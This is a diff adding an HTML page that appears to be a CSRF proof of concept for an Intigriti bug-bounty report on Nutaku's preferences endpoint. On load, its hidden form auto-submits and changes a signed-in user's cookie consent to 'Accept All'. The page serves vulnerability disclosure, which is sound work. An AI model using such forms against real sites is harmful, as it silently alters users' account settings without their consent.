@@ -1,0 +1,19 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"><title>CSRF PoC for Intigriti report AYLO F4</title>
+<style>body{font:15px/1.5 system-ui,sans-serif;max-width:46em;margin:3em auto;padding:0 1em}
+code{background:#eee;padding:1px 4px}h1{font-size:1.25em}</style></head>
+<body>
+<h1>CSRF proof of concept, Intigriti report on the Nutaku preferences endpoint</h1>
+<p>This page is the attacker site. It is served from <code>nguyenkhai98.github.io</code>, which has
+nothing to do with Nutaku. Loading it submits one hidden form to
+<code>https://www.nutaku.net/members/profile/edit/preferences/</code>.</p>
+<p>The form carries no CSRF token, because this page has no way to know one. The browser attaches
+the Nutaku session cookie by itself, and it sets <code>Origin</code> to this site.</p>
+<p>Open this page while signed in to Nutaku. Your cookie consent record changes to
+<em>Accept All Cookies</em> and the response <code>{"code":0}</code> appears.</p>
+<form id="f" method="POST" action="https://www.nutaku.net/members/profile/edit/preferences/">
+<input type="hidden" name="cookieConsent[accept]" value="all">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body></html>
